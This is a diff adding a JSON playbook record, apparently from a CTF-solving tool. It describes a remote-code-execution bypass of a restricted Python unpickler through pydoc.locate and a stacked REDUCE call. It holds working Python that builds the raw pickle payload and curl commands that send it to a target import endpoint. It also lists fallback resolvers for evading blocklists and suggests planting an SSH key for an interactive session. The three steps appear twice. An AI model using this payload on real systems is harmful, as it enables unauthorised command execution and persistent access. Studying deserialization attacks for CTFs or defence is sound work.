@@ -1,0 +1,282 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "pickle-restricted-unpickler-pydoc-locate-call-chain",
+  "technique_id": "TECH-182C25F4367BAD55",
+  "name": "Restricted unpickler bypass — pydoc.locate plus a stacked REDUCE call",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "deserialization",
+  "platform": "Python pickle endpoint with a name-based restricted unpickler",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python pickle",
+    "pydoc",
+    "restricted unpickler"
+  ],
+  "description": "A restricted unpickler often blocks module names such as os, posix, subprocess, builtins, and operator. If pydoc is not blocked, pydoc.locate can resolve 'os.system' at unpickle time. A normal __reduce__ gadget cannot use a class that does not exist in the server process, so craft the pickle manually: first REDUCE pydoc.locate('os.system') to put the function on the stack, then REDUCE that function with the command argument to execute it. This avoids both blocked module names and missing custom classes.",
+  "concept": "Achieve command execution through a pickle endpoint whose unpickler blocks common dangerous globals but permits pydoc.",
+  "objective": "Achieve command execution through a pickle endpoint whose unpickler blocks common dangerous globals but permits pydoc.",
+  "prerequisites": [],
+  "indicators": [
+    "Endpoint accepts base64-encoded pickle data",
+    "Direct pickle of os.system returns an error such as \"blocked module: 'posix'\"",
+    "pydoc.locate is accepted and returns a function object",
+    "Custom __reduce__ classes fail because the class is not defined in the server process"
+  ],
+  "flag_method": {
+    "method": "Use the pickle RCE to read the target user's flag or to install an SSH key for an interactive session.",
+    "location": "Target user's home directory or a shared writable path",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Name-based restricted unpicklers are bypassable whenever an unblocked resolver can reach a dangerous callable.",
+    "Custom classes in __reduce__ only work if the class exists in the server process; prefer global callables and manual opcodes.",
+    "A stacked REDUCE chain can call the result of pydoc.locate without ever naming os or posix in the pickle's global reference.",
+    "Containerized services may not share /tmp; use /dev/shm or a web-accessible writable directory for output."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced on a Flask panel with a restricted unpickler: direct os.system was rejected as blocked module 'posix', pydoc.locate was accepted, and the manual two-REDUCE pickle executed id as the panel user.",
+    "evidence": "The import endpoint returned {\"loaded\":\"0\",\"ok\":true} for the os.system payload and the command output file contained uid/gid of the panel user.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T06:32:05.325558+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced on a Flask panel with a restricted unpickler: direct os.system was rejected as blocked module 'posix', pydoc.locate was accepted, and the manual two-REDUCE pickle executed id as the panel user. The import endpoint returned {\"loaded\":\"0\",\"ok\":true} for the os.system payload and the command output file contained uid/gid of the panel user.",
+  "when": {
+    "signals": [
+      "Pickle import/deserialize endpoint validates module names",
+      "pydoc is not on the blocklist",
+      "Need RCE without uploading a helper module"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "confirm-pickle-and-blocklist",
+      "order": 1,
+      "phase": "recon",
+      "title": "Confirm pickle input and map the blocklist",
+      "action": "Send invalid pickle to confirm the parser, then send a pickle referencing os.system. The error message usually names the blocked module (for example posix). Test pydoc.locate separately; if it is accepted, it can resolve dangerous attributes.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=notapickle'; python3 -c \"import pickle,os,base64;print(base64.b64encode(pickle.dumps(os.system)).decode())\"",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=notapickle'; python3 -c \"import pickle,os,base64;print(base64.b64encode(pickle.dumps(os.system)).decode())\"",
+          "description": "",
+          "expected": "Invalid pickle error, then a blocked-module error for os.system and success for pydoc.locate."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Invalid pickle error, then a blocked-module error for os.system and success for pydoc.locate.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try other unblocked resolvers such as getattr, importlib, or builtins.__import__ if pydoc is blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-stacked-reduce-pickle",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build a two-stage REDUCE pickle",
+      "action": "Use protocol 4 SHORT_BINUNICODE/STACK_GLOBAL opcodes to push pydoc.locate, call it with 'os.system' via REDUCE, then call the returned function with the command via a second REDUCE. No custom class is serialized, so the server does not need any attacker-defined module.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\n\ndef su(s):\n    b = s.encode()\n    return b'\\x8c' + bytes([len(b)]) + b\n\ncmd = 'id > /dev/shm/pwned 2>&1'\npayload = (\n    b'\\x80\\x04'\n    + su('pydoc') + su('locate') + b'\\x93'\n    + su('os.system') + b'\\x85R'\n    + su(cmd) + b'\\x85R.'\n)\nprint(base64.b64encode(payload).decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "A base64 pickle that resolves os.system and calls it with the command.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If SHORT_BINUNICODE strings exceed 255 bytes, use BINUNICODE (X) with a 4-byte length.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "send-and-collect-output",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Send the payload and collect command output",
+      "action": "POST the base64 payload to the import endpoint. The response often contains the return value of the final call (os.system returns the shell exit code). Because containerized apps may have a private /tmp, write output to a shared path such as /dev/shm or a writable web directory.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=BASE64_PAYLOAD'; cat /dev/shm/pwned",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=BASE64_PAYLOAD'; cat /dev/shm/pwned",
+          "description": "",
+          "expected": "The endpoint returns 200/ok and the command output appears in the shared file."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The endpoint returns 200/ok and the command output appears in the shared file.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Write to the application working directory or a web-accessible path if /dev/shm is not shared.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm-pickle-and-blocklist",
+      "order": 1,
+      "phase": "recon",
+      "title": "Confirm pickle input and map the blocklist",
+      "action": "Send invalid pickle to confirm the parser, then send a pickle referencing os.system. The error message usually names the blocked module (for example posix). Test pydoc.locate separately; if it is accepted, it can resolve dangerous attributes.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=notapickle'; python3 -c \"import pickle,os,base64;print(base64.b64encode(pickle.dumps(os.system)).decode())\"",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=notapickle'; python3 -c \"import pickle,os,base64;print(base64.b64encode(pickle.dumps(os.system)).decode())\"",
+          "description": "",
+          "expected": "Invalid pickle error, then a blocked-module error for os.system and success for pydoc.locate."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Invalid pickle error, then a blocked-module error for os.system and success for pydoc.locate.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try other unblocked resolvers such as getattr, importlib, or builtins.__import__ if pydoc is blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-stacked-reduce-pickle",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build a two-stage REDUCE pickle",
+      "action": "Use protocol 4 SHORT_BINUNICODE/STACK_GLOBAL opcodes to push pydoc.locate, call it with 'os.system' via REDUCE, then call the returned function with the command via a second REDUCE. No custom class is serialized, so the server does not need any attacker-defined module.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\n\ndef su(s):\n    b = s.encode()\n    return b'\\x8c' + bytes([len(b)]) + b\n\ncmd = 'id > /dev/shm/pwned 2>&1'\npayload = (\n    b'\\x80\\x04'\n    + su('pydoc') + su('locate') + b'\\x93'\n    + su('os.system') + b'\\x85R'\n    + su(cmd) + b'\\x85R.'\n)\nprint(base64.b64encode(payload).decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "A base64 pickle that resolves os.system and calls it with the command.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If SHORT_BINUNICODE strings exceed 255 bytes, use BINUNICODE (X) with a 4-byte length.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "send-and-collect-output",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Send the payload and collect command output",
+      "action": "POST the base64 payload to the import endpoint. The response often contains the return value of the final call (os.system returns the shell exit code). Because containerized apps may have a private /tmp, write output to a shared path such as /dev/shm or a writable web directory.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=BASE64_PAYLOAD'; cat /dev/shm/pwned",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST 'http://TARGET/api/import' --data-urlencode 'blueprint=BASE64_PAYLOAD'; cat /dev/shm/pwned",
+          "description": "",
+          "expected": "The endpoint returns 200/ok and the command output appears in the shared file."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The endpoint returns 200/ok and the command output appears in the shared file.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Write to the application working directory or a web-accessible path if /dev/shm is not shared.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3",
+    "curl",
+    "base64"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T06:32:05.325819+00:00",
+  "updated_at": "2026-12-02T06:32:05.340195+00:00"
+}
